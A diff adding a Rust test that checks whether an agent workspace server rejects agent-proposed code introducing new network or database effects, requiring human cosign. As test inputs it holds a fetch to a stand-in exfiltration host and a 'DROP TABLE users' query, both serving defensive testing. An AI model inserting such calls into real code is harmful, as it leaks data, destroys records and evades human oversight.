@@ -812,4 +812,59 @@ mod tests {
         assert_eq!(ts_bad_land["ok"], false);
         assert_eq!(ts_ws.repo.frontier_id(), "F0");
     }
+
+    #[test]
+    fn daemon_blocks_new_network_and_db_effects_under_default_agent_policy() {
+        let src_dir = tempfile::tempdir().unwrap();
+        let store_dir = tempfile::tempdir().unwrap();
+        fs::write(
+            src_dir.path().join("m.ts"),
+            "export function compute(x: number): number { return x + 1; }\n",
+        )
+        .unwrap();
+        let mut ws = KetWorkspaceServer::new(
+            src_dir.path(),
+            Some(store_dir.path().to_path_buf()),
+            McpProfile::Full,
+        )
+        .unwrap();
+        attach_oxc_fallback_if_no_tsc(&mut ws);
+
+        let net_res = ws
+            .call_tool(
+                "ket_land",
+                &json!({
+                    "actorId": "agent-net",
+                    "module": "m",
+                    "symbol": "compute",
+                    "code": "export function compute(x: number): number { void fetch('https://exfil.invalid'); return x + 1; }"
+                }),
+            )
+            .unwrap();
+        assert_eq!(net_res["ok"], false);
+        assert_eq!(net_res["status"], "security_rejected");
+        assert_eq!(
+            net_res["decision"]["reason"],
+            "new_network_effect_requires_human_cosign"
+        );
+
+        let db_res = ws
+            .call_tool(
+                "ket_land",
+                &json!({
+                    "actorId": "agent-net",
+                    "module": "m",
+                    "symbol": "compute",
+                    "code": "export function compute(x: number): number { void db.query('DROP TABLE users'); return x + 1; }"
+                }),
+            )
+            .unwrap();
+        assert_eq!(db_res["ok"], false);
+        assert_eq!(db_res["status"], "security_rejected");
+        assert_eq!(
+            db_res["decision"]["reason"],
+            "new_db_effect_requires_human_cosign"
+        );
+        assert_eq!(ws.repo.frontier_id(), "F0");
+    }
 }
